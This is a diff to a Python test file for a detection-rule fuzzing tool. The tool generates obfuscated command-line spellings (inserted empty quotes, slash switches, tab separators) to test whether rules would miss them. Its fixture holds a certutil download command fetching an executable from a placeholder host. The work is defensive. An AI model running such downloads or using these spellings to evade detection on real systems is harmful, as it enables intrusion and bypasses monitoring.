@@ -38,6 +38,8 @@ detection:
   selection: {EventID: 4625}
   condition: selection
 """
+CERTUTIL = {"Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil.exe -urlcache -split -f http://x/a.exe a.exe"}
+
 
 
 def tool(name: str, *args: str, cwd: Path | None = None) -> subprocess.CompletedProcess:
@@ -130,8 +132,8 @@ class ARuleFromOutside(unittest.TestCase):
         self.assertEqual(told["state"], "held")
         self.assertGreater(told["tried"], 0)
         self.assertIn(f"{told['tried']} tried on that event", printed)
-        self.assertIn("not every spelling there is", printed)
-        self.assertIn("next: rasd doctor EXPORT", printed)
+        self.assertIn("none slips past", printed)
+        self.assertEqual({e["category"] for e in told["plausible"]}, {"plausible"})
 
     def test_a_rule_that_is_not_a_process_creation_is_said_not_to_be_tried(self):
         told, printed = self.certify_file(LOGON)
@@ -142,6 +144,49 @@ class ARuleFromOutside(unittest.TestCase):
         out = tool("certify", "--filter", "T1046")
         self.assertEqual(out.returncode, 0, out.stderr)
         self.assertNotIn("spellings", out.stdout)
+
+
+class WiderSpellings(unittest.TestCase):
+    """Spellings that hold for most command-line programs are offered as plausible and kept out of the gate."""
+
+    def names(self, event: dict, wider: bool) -> dict:
+        import fuzz
+        return {name: (cat, new) for name, cat, new in fuzz.variants(event, wider)}
+
+    def test_the_gate_s_own_set_is_unchanged_by_them(self):
+        self.assertFalse(set(self.names(CERTUTIL, False)) & {"arg_empty_quotes", "arg_quoted_half", "arg_tab_separator"})
+
+    def test_quotes_inside_an_argument_a_slash_for_a_dash_and_a_tab_are_added_as_plausible(self):
+        got = self.names(CERTUTIL, True)
+        self.assertEqual(got["arg_empty_quotes"][1]["CommandLine"], 'certutil.exe -url""cache -sp""lit -f http://""x/a.exe a.""exe')
+        self.assertEqual(got["arg_quoted_whole"][1]["CommandLine"], 'certutil.exe "-urlcache" "-split" "-f" http://x/a.exe a.exe')
+        self.assertEqual(got["switch_dash_to_slash"][1]["CommandLine"], "certutil.exe /urlcache /split /f http://x/a.exe a.exe")
+        self.assertIn("\t", got["arg_tab_separator"][1]["CommandLine"])
+        for name in ("arg_empty_quotes", "arg_quoted_half", "arg_quoted_whole", "switch_dash_to_slash", "arg_tab_separator"):
+            self.assertEqual(got[name][0], "plausible", name)
+
+    def test_an_argument_already_quoted_is_left_as_it_is(self):
+        event = {**CERTUTIL, "CommandLine": 'certutil.exe -f "C:\\Program Files\\a b.exe"'}
+        self.assertIn('"C:\\Program Files\\a b.exe"', self.names(event, True)["arg_quoted_whole"][1]["CommandLine"])
+
+    def test_a_process_that_is_not_windows_gets_none_of_them(self):
+        event = {"Image": "/usr/bin/bash", "CommandLine": "bash -c whoami --all"}
+        self.assertEqual(set(self.names(event, True)), set(self.names(event, False)))
+
+    def test_powershell_keeps_its_own_spellings(self):
+        event = {"Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "CommandLine": "powershell.exe -enc AAAA"}
+        self.assertFalse(set(self.names(event, True)) - set(self.names(event, False)))
+
+    def test_a_plausible_spelling_cannot_be_made_a_gate(self):
+        self.assertEqual(tool("fuzz", "--wider", "--check").returncode, 2)
+        self.assertEqual(tool("fuzz", "--wider", "--update-baseline").returncode, 2)
+
+    def test_an_outside_rule_is_told_which_may_slip_and_to_try_them(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            (Path(tmp) / "rule.yml").write_text(PLAIN, encoding="utf-8")
+            out = tool("certify", "rule.yml", cwd=Path(tmp))
+        self.assertIn("may slip", out.stdout)
+        self.assertIn("run each once against the program the rule names", out.stdout)
 
 
 class TheScan(unittest.TestCase):
